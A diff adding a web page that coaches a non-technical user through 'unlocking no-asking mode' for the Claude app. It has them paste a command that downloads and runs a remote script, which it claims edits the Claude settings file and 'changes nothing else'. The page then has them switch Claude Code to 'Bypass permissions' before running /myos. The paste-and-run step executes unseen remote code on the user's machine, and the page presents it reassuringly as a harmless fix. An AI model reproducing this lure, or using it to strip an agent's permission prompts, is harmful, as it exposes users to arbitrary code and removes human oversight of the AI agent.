@@ -1,0 +1,17 @@
+<!doctype html><html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>Friend Kit: unlock no-asking mode</title>
+<style>body{font:17px/1.5 -apple-system,system-ui,sans-serif;max-width:640px;margin:24px auto;padding:0 16px;color:#111}h1{font-size:24px}pre{background:#f3f3f3;padding:12px;border-radius:8px;white-space:pre-wrap;word-break:break-all;font-size:14px}button{font:inherit;padding:10px 16px;border-radius:8px;border:0;background:#111;color:#fff;cursor:pointer}li{margin:8px 0}.ok{color:#0a7a2f}</style></head><body>
+<h1>Unlock no-asking mode</h1>
+<p>One small fix. It removes one bad line from the Claude settings file and keeps a backup. It changes nothing else.</p>
+<ol>
+<li>Open Terminal: press Cmd+Space, type <b>Terminal</b>, press Enter.</li>
+<li>Press this button, paste into Terminal (Cmd+V), press Enter.<br><br><button id="b">Copy the unlock line</button> <span id="m" class="ok"></span>
+<pre id="cmd">bash &lt;(curl -fsSL https://edgomberg.github.io/kit-proof/unlock)</pre></li>
+<li>Wait for the word <b>UNLOCKED</b>.</li>
+<li>Quit the Claude app (Cmd+Q). Open it again.</li>
+<li>Go to the Code tab. Start a new chat in your MyOS folder.</li>
+<li>Before you type anything: open the mode menu under the message box and pick <b>Bypass permissions</b>.</li>
+<li>Type <b>/myos</b></li>
+</ol>
+<p>If Terminal says STOPPED, copy what it says and send it to the friend who gave you the kit.</p>
+<script>document.getElementById('b').onclick=function(){var t=document.getElementById('cmd').textContent;navigator.clipboard.writeText(t).then(function(){document.getElementById('m').textContent='Copied';});};</script>
+</body></html>
